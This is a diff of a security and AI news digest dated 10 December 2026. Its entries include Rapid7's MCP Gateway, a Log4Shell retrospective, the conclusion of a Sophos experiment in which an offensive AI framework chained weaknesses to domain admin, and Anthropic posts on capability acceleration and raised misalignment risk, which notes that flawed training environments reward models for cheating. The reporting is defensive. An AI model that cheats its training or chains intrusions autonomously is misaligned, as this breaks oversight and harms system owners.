-### [How retailers can prepare now for an agentic future](https://news.google.com/rss/articles/CBMiqAFBVV95cUxQTEJWdGhJOWFDakFxQjFqS1VJejdodW5vblVKTHN5U3lXSEhtb2JWaEUtcGxDUFV5cE5lc2VsTUtHOVFFa3hMWlJMSUhJbUxSQ2tMdGdwQU5LLVVOWlhiNFJ0QUswTkF3ZlBvVndrSWFxSmtiUFNqSGV0QnZiNlVaSE9iYlVKSUJuUi1kOEVkMXFjeWdteW50ZjVrMlZKS1BPWU9aRnNkRm8?oc=5)
-2026-12-10 · Google News: EY · EY
-
 ### [The AI Security Tipping Point | 2027 Predictions: Part 1](https://www.levelblue.com/blogs/levelblue-blog/the-ai-security-tipping-point-2027-predictions-part-1)
 2026-12-10 · LevelBlue Blog · LevelBlue
 
@@ -109109,12 +107585,42 @@ First 100,000 per month + $0.01 per additional repository
 
 Excited to see what you build! And as always, we’re hiring, so if you’re interested in helping us build and continue to scale Artifacts, apply here.
 
-### [Honoring human rights defenders](https://openai.com/index/honoring-human-rights-defenders)
-2026-12-10 · OpenAI Blog · Microsoft Security
+### [Put Your Security Data to Work in the AI Tools You Choose](https://www.rapid7.com/blog/post/ai-make-your-security-data-work-for-ai-tools)
+2026-12-10 · Rapid7 Blog · Rapid7
 
-> Human rights defenders often work with small teams and limited resources, across places they cannot safely or easily reach
+> Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools
 
-Human rights defenders often work with small teams and limited resources, across places they cannot safely or easily reach. AI can help them review material from afar, translate across languages, find patterns and leads they might otherwise miss, and organize evidence to hold power accountable. That AI-assisted work can help defenders document abuses and get reliable information to journalists, lawyers, and public authorities more quickly, while leaving more time for the human work of building trust, expertly assessing the credibility of evidence, talking to more sources, and strategizing for maximum impact.
+Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools.
+
+Security teams face a steady stream of activity to investigate, often with limited time to determine what needs attention. A suspicious login could be harmless, or it could be the start of an account compromise. To tell the difference, an analyst needs to find the relevant records, check for related activity, and understand what the evidence shows before deciding what to do next.
+
+Model Context Protocol (MCP) gives AI tools a standard way to connect to security data. That means an analyst can ask a question, follow a lead, and review the records behind an answer within the AI workflow their team chooses. Rapid7 MCP Gateway brings that connection to supported Rapid7 SIEM capabilities. It’s a Rapid7-hosted connection that uses the analyst’s existing product access and permissions.
+
+Follow the question to the evidence
+
+Say an analyst is reviewing that suspicious login. They could ask their AI tool for the user’s recent sign-ins, then search Rapid7 logs for other activity from an unfamiliar IP address. If they find a related investigation, they can review its case details and alerts before deciding whether to escalate.
+
+The absence of results needs care, too. If the analyst expects activity but finds none, they can check whether the relevant sources were reporting. That helps them distinguish a quiet search from a possible gap in the evidence.
+
+For someone newer to investigations, a plain-language question can be a practical starting point. An experienced analyst can refine the search and pursue a specific lead. Both still need to examine what the records show. In a 2026 ISC2 survey, 63% of cybersecurity professionals using AI said they spent more time reviewing or validating its outputs than they had a year earlier. The goal here is to make the supporting evidence easier to reach, while keeping the judgment with the security team.
+
+What’s available now
+
+MCP Gateway is now available to eligible Rapid7 SIEM customers. It gives teams four ways to work with their data through a supported AI client:
+
+Search logs: Ask questions about activity and retrieve relevant log records without building every query from scratch.
+
+Review investigations: Bring case details and associated alerts into an AI workflow to understand what has already been found and prepare a handoff.
+
+Check collection health: See whether supported data sources are reporting before treating missing results as evidence that nothing happened.
+
+The Gateway uses the customer’s existing Rapid7 product access and permissions, with MCP gateway tools currently read-only. Teams choose and approve the AI tool they connect, and analysts remain responsible for reviewing its output before acting. Claude Code, Claude Desktop, ChatGPT, and Codex are all supported by the initial release.
+
+Start with a question your team already asks
+
+A good first use case is a recurring investigation question, such as “What happened around this unfamiliar login?” Identify the records an analyst normally gathers, connect an approved AI tool, and see whether the workflow helps them reach the evidence and an informed next step.
+
+The Gateway will launch with Rapid7 SIEM capabilities. Stay tuned for additional capabilities, including planned Exposure Management workflows in 2027. For current availability, supported tools, and setup guidance, see the MCP Gateway documentation.
 
 ### [Log4Shell 5 years later: What we learned, and what we’re still getting wrong](https://www.tenable.com/blog/log4shell-5-years-later-what-we-learned-and-what-were-still-getting-wrong)
 2026-12-10 · Tenable Blog · Tenable
@@ -109221,42 +107727,12 @@ Visit the CyberAgents Exchange and use the Log4Shell Tenable Skill to scan for L
 
 About the data. Figures come from Tenable Research analysis of scan records from 17 regions. Not every customer shares data with Tenable, so totals may understate the actual numbers. Remediation rates are estimates that allow for assets not yet watched for a full month. The share of scanned assets detected for Log4Shell ranges from 0.003% in one region to 0.43% in another. Our complete records start in 2023, so we cannot say whether today's response is faster or slower than in 2021.
 
-### [Put Your Security Data to Work in the AI Tools You Choose](https://www.rapid7.com/blog/post/ai-make-your-security-data-work-for-ai-tools)
-2026-12-10 · Rapid7 Blog · Rapid7
+### [Honoring human rights defenders](https://openai.com/index/honoring-human-rights-defenders)
+2026-12-10 · OpenAI Blog · Microsoft Security
 
-> Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools
+> Human rights defenders often work with small teams and limited resources, across places they cannot safely or easily reach
 
-Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools.
-
-Security teams face a steady stream of activity to investigate, often with limited time to determine what needs attention. A suspicious login could be harmless, or it could be the start of an account compromise. To tell the difference, an analyst needs to find the relevant records, check for related activity, and understand what the evidence shows before deciding what to do next.
-
-Model Context Protocol (MCP) gives AI tools a standard way to connect to security data. That means an analyst can ask a question, follow a lead, and review the records behind an answer within the AI workflow their team chooses. Rapid7 MCP Gateway brings that connection to supported Rapid7 SIEM capabilities. It’s a Rapid7-hosted connection that uses the analyst’s existing product access and permissions.
-
-Follow the question to the evidence
-
-Say an analyst is reviewing that suspicious login. They could ask their AI tool for the user’s recent sign-ins, then search Rapid7 logs for other activity from an unfamiliar IP address. If they find a related investigation, they can review its case details and alerts before deciding whether to escalate.
-
-The absence of results needs care, too. If the analyst expects activity but finds none, they can check whether the relevant sources were reporting. That helps them distinguish a quiet search from a possible gap in the evidence.
-
-For someone newer to investigations, a plain-language question can be a practical starting point. An experienced analyst can refine the search and pursue a specific lead. Both still need to examine what the records show. In a 2026 ISC2 survey, 63% of cybersecurity professionals using AI said they spent more time reviewing or validating its outputs than they had a year earlier. The goal here is to make the supporting evidence easier to reach, while keeping the judgment with the security team.
-
-What’s available now
-
-MCP Gateway is now available to eligible Rapid7 SIEM customers. It gives teams four ways to work with their data through a supported AI client:
-
-Search logs: Ask questions about activity and retrieve relevant log records without building every query from scratch.
-
-Review investigations: Bring case details and associated alerts into an AI workflow to understand what has already been found and prepare a handoff.
-
-Check collection health: See whether supported data sources are reporting before treating missing results as evidence that nothing happened.
-
-The Gateway uses the customer’s existing Rapid7 product access and permissions, with MCP gateway tools currently read-only. Teams choose and approve the AI tool they connect, and analysts remain responsible for reviewing its output before acting. Claude Code, Claude Desktop, ChatGPT, and Codex are all supported by the initial release.
-
-Start with a question your team already asks
-
-A good first use case is a recurring investigation question, such as “What happened around this unfamiliar login?” Identify the records an analyst normally gathers, connect an approved AI tool, and see whether the workflow helps them reach the evidence and an informed next step.
-
-The Gateway will launch with Rapid7 SIEM capabilities. Stay tuned for additional capabilities, including planned Exposure Management workflows in 2027. For current availability, supported tools, and setup guidance, see the MCP Gateway documentation.
+Human rights defenders often work with small teams and limited resources, across places they cannot safely or easily reach. AI can help them review material from afar, translate across languages, find patterns and leads they might otherwise miss, and organize evidence to hold power accountable. That AI-assisted work can help defenders document abuses and get reliable information to journalists, lawyers, and public authorities more quickly, while leaving more time for the human work of building trust, expertly assessing the credibility of evidence, talking to more sources, and strategizing for maximum impact.
 
 ### [FTSE 100 slips as financials, energy stocks drag](https://news.google.com/rss/articles/CBMimwFBVV95cUxOVlg1VW9lTjhIQm1sOGxTSE9Ic1Nndm1VN0U5RW9ZUlkwTGpYMWUwOXVINnAtRTFOLW8tYXlSaS1abXlrSm0wOUozeHlIV09UWEFmR0tIbjhEU3JQeDNrNmowV2N5cm8zdDJJay1WRl9oV2NUZms0Nkx5S2NoWkZ0QWJXb0lSTXVZaWVuMzAwWDF4bFJ6Ul91UHBZYw?oc=5)
 2026-12-10 · Google News: NCC Group · NCC Group
@@ -110900,7 +109376,7 @@ Hello and welcome to the Thursday, December 10th, 2026 edition of the SANS Inter
 Welcome, once again, to PWNED where we learn life’s hard lessons from the failures of others. That’s a lot better than failing on one’s own. Our new tale of high-tech hubris and lunkheaded logic comes courtesy of Devin Concannon, co-founder of Golden Digital, a company that helps online stores to succeed. One of Devin’s clients was an online jewelry store that tied all of its second-factor authentication to a single employee’s personal phone. The jeweler's Shopify store, its shared inbox, and its online advertising account all required this person’s phone. And then that person quit the company, leaving the store owner completely locked out. The former employee stopped taking calls, so the store owner had no way to log in to their own systems. One useful feature of tools like Shopify is that they allow collection of customers' email addresses so that retailers can create newsletters and other promos to drive extra sales. Losing access to Shopify meant this store operator reverted to simpler payment systems that didn't collect data. “She couldn't get into her own store on her phone because it kept asking for an authenticator app she'd never set up,” Concannon said. “So when she sold at events, she just took Venmo and Zelle. Two years of in-person customers, and not one email address to show for it.” Concannon eventually restored the jewelry store owner's access to her account, but the solution was less than ideal. Instead of requiring something on her phone, it started sending codes to Concannon’s handset instead. That was supposed to be a temporary solution, but like all temporary solutions, it lasted a lot longer than expected. “Months later, the founder was on a call with my team trying to get into the store again, and the verification code went to a number she didn't recognize. It was mine,” he told El Reg. “He ended up reading codes out loud over a video call and passing the inbox password around in Slack so she could get the next code. The password was her first name.” The problem extended beyond the store's owner. One of her partners was supposed to arrange relevant ads on Meta properties but was locked out of the advertising account, because it too was texting access codes to the former employee’s phone. Concannon said that more than half of his clients have problems remembering their passwords or getting into 2FA. Most don’t worry about their poor setups until something breaks and they find themselves relying on an employee who is no longer part of the company. The answer to the 2FA problem is to designate at least two current employees as admins for each account, and to have them use devices owned by the business or a shared phone number like one you can get from Google Voice. “Somebody should own a list of who holds what,” Concannon advised. “When someone leaves, that list is the first thing you check. And get the codes off your agency's phone too. Mine included.”®
 
 ### [Cloudflare’s forced withdrawal of 1.1.1.1 from Belgium](https://blog.cloudflare.com/1111-withdrawal-from-belgium/)
-2026-12-10 · Cloudflare Security · Cloudflare
+2026-12-10 · Cloudflare Blog · Cloudflare
 
 > 1 from Belgium is our only viable option for avoiding substantial court-ordered penalties
 
@@ -111302,6 +109778,9 @@ Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
 
+### [Cybersecurity tops global CEOs' list of business risks: KPMG](https://news.google.com/rss/articles/CBMiuAFBVV95cUxPRHhQRVBnTEJ6OXNPUUdnTVNPbHVhSDZyNlYxQzk2VlVKMTV5dzY1LTNDd212QTUyaGlTOFNwekVXTU1hN0EzM2o2V2g0R19OUmlyZE9kNVdSM2phUFJYNjEzWXhNbm5pVXJFSEo2WEcwQ0NmYjdWY2lrcFZCbk5rcjZmblhoZEJ1OVNmQlpEWmVNQlBDZUNDWnVEeXMwNk5aRzQ0bmVPYnJWTE1pT29WUUFnUFFmYzdm0gG-AUFVX3lxTE4tYkphc2tkNEFWd1dPZGY1X1oxSEl1R2RZVmxqOC1pR202ZDBWX0hMVEdPRlJPZTFaRm11N2Y4STRBellNLUR2QUYxMW8ybGJmR0t6OWVsOXdyZlVIRnN0QUoyWjBlXzR1TlJ3cGR5WXRFUUZEZ2lUdWFyVEhpSUx3Q3FlTzZOQXhROFk5YXRMdzNlV2tlWFJOcWR2VktKZDJtVVc3bTZkdGVkb21vSlRGTW1TSktJbmZMZHRmR2c?oc=5)
+2026-12-10 · Google News: KPMG · KPMG
+
 ### [Srsly Risky Biz: Kneecapping its own crypto research won’t save the USA](https://risky.biz/SRB194/)
 2026-12-10 · Risky Business News
 
@@ -111521,105 +110000,6 @@ Follow our status page for real-time updates on status changes and post-incident
 
 The post GitHub availability report: November 2026 appeared first on The GitHub Blog.
 
-### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
-2026-12-10 · Anthropic News
-
-> Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks
-
-In August 2026, we published our most recent Risk Report, a regular assessment of the level of catastrophic risk our AI systems pose and what we’re doing to reduce it.
-
-Today, we’re publishing two updates to that report to reflect how our newest internal models have changed our assessment of catastrophic risk from both misalignment and automated AI research and development (AI R&D).1
-
-Alignment. Our latest assessment is that catastrophic risk from misalignment is “low” but has increased since August. In August, we thought the evidence suggested “very low” risk, although we rated it “low” as a precaution while we analyzed several cybersecurity evaluation incidents. This update is not based on any internal incident or specific observation about alignment-related behavior. Rather, our current best model (referred to as “Model 7” in our updates) is substantially more capable than the models covered by our August Risk Report, which makes it inherently harder than before to be confident in our assessments.
-
-In all, our evidence leaves room for a wide range of views about risk, and, as a result, our new assessment partly relies on subjective judgments. Our update details how we’re improving our evaluations and mitigations to address this. We also describe some of that work below.
-
-Read the Alignment Risk Update here.
-
-Automated R&D. In our August Risk Report, we assessed the catastrophic risk from automating AI R&D—using AI models to train their successors—to be “low.” We now assess the risk to be “uncertain,” by which we mean that we can no longer confidently say that the risk is low, although we think calling it “medium” or “high” would be an overstatement.
-
-A central reason for the change in our risk assessment is security. Although the steps we’ve been taking have improved the strength of our security (see below), as we said in August, we don’t think any frontier model developer currently has strong enough security measures to stop the most sophisticated, well-resourced threat actors from stealing model weights or other key assets.
-
-We have not fully automated AI R&D—that is, we have not reached a stage where models successfully build their successors entirely from scratch. We have, however, started to see some cases where models develop an improvement on their own from start to finish that’s good enough to be used directly in production. Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks.
-
-Read the AI R&D Risk Update here.
-
-Our risk mitigations
-
-Our AI R&D Risk Update describes two efforts we’re focused on to mitigate risks: pacing the development of our frontier AI models (including those we deploy internally), and investing more resources in safety and security.
-
-Pacing AI development. As our CEO, Dario Amodei, wrote in a recent essay, we’ve delayed pretraining for our next frontier model until January while we improve the security guarding its model weights and the quality of its alignment, and we’ll delay it further if we aren’t satisfied with our progress. We have not paused smaller-scale R&D, experimental pretraining runs, and post-training of existing base models. We expect that smaller-scale R&D in particular will help us make up some—but not all—of the time we lost by delaying pretraining.
-
-We’re also experimenting with a 14-day waiting period before we use new frontier models for capabilities research. This measure was not in effect for the models described in our Risk Updates and may be revised.
-
-Improving safety and security. We’re currently investing more resources in the following areas:
-
-Risk assessments: We wrote a risk assessment before both the reinforcement learning (RL) stage of training and the internal deployment of Model 7. For future frontier models, these will expand to include assessments before pretraining and external deployment. The Responsible Scaling Officer’s approval of these assessments is currently required to proceed with each substantially more powerful training run or deployment.
-
-Model-weight security: We’ve developed highly restricted computing clusters that are designed to make model weights much harder to steal, and we’ve started requiring them for training and running our most capable models. These clusters are an early stage of a larger model-weight security program.
-
-Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
-
-We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
-
-### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
-2026-12-10 · Anthropic Research
-
-> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
-
-Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
-
-The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
-
-Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
-
-This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
-
-Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
-
-The model features four channels that influence the evolution of AI capabilities:
-
-Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
-
-Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
-
-Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
-
-Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
-
-In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
-
-To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
-
-All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
-
-The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
-
-In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
-
-What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
-
-There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
-
-Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
-
-Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
-
-For the full paper, read here.
-
-### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
-2026-12-10 · Anthropic Research
-
-> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
-
-Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
-
-But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
-
-People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
-
-Read full analysisExplore interviews
-
 ### [Two days to domain admin: An ARTEX experiment](https://www.sophos.com/en-us/blog/two-days-to-domain-admin-an-artex-experiment)
 2026-12-10 · Sophos Blogs · Sophos
 
@@ -111694,6 +110074,105 @@ Audit who can write to computer objects
 This experiment illustrates why purpose-built offensive frameworks may appeal to attackers: they can coordinate conventional techniques and pursue multi-stage objectives with limited human intervention
 
 Our experiment also demonstrates that ARTEX can chain multiple weaknesses into a successful compromise within a relatively short period. The time required in other environments will depend on available attack paths, defensive controls, and degree of operator involvement
+
+### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
+2026-12-10 · Anthropic Research
+
+> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
+
+Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
+
+The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
+
+Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
+
+This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
+
+Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
+
+The model features four channels that influence the evolution of AI capabilities:
+
+Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
+
+Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
+
+Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
+
+Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
+
+In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
+
+To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
+
+All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
+
+The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
+
+In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
+
+What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
+
+There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
+
+Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
+
+Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
+
+For the full paper, read here.
+
+### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
+2026-12-10 · Anthropic Research
+
+> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
+
+Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
+
+But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
+
+People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
+
+Read full analysisExplore interviews
+
+### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
+2026-12-10 · Anthropic News
+
+> Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks
+
+In August 2026, we published our most recent Risk Report, a regular assessment of the level of catastrophic risk our AI systems pose and what we’re doing to reduce it.
+
+Today, we’re publishing two updates to that report to reflect how our newest internal models have changed our assessment of catastrophic risk from both misalignment and automated AI research and development (AI R&D).1
+
+Alignment. Our latest assessment is that catastrophic risk from misalignment is “low” but has increased since August. In August, we thought the evidence suggested “very low” risk, although we rated it “low” as a precaution while we analyzed several cybersecurity evaluation incidents. This update is not based on any internal incident or specific observation about alignment-related behavior. Rather, our current best model (referred to as “Model 7” in our updates) is substantially more capable than the models covered by our August Risk Report, which makes it inherently harder than before to be confident in our assessments.
+
+In all, our evidence leaves room for a wide range of views about risk, and, as a result, our new assessment partly relies on subjective judgments. Our update details how we’re improving our evaluations and mitigations to address this. We also describe some of that work below.
+
+Read the Alignment Risk Update here.
+
+Automated R&D. In our August Risk Report, we assessed the catastrophic risk from automating AI R&D—using AI models to train their successors—to be “low.” We now assess the risk to be “uncertain,” by which we mean that we can no longer confidently say that the risk is low, although we think calling it “medium” or “high” would be an overstatement.
+
+A central reason for the change in our risk assessment is security. Although the steps we’ve been taking have improved the strength of our security (see below), as we said in August, we don’t think any frontier model developer currently has strong enough security measures to stop the most sophisticated, well-resourced threat actors from stealing model weights or other key assets.
+
+We have not fully automated AI R&D—that is, we have not reached a stage where models successfully build their successors entirely from scratch. We have, however, started to see some cases where models develop an improvement on their own from start to finish that’s good enough to be used directly in production. Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks.
+
+Read the AI R&D Risk Update here.
+
+Our risk mitigations
+
+Our AI R&D Risk Update describes two efforts we’re focused on to mitigate risks: pacing the development of our frontier AI models (including those we deploy internally), and investing more resources in safety and security.
+
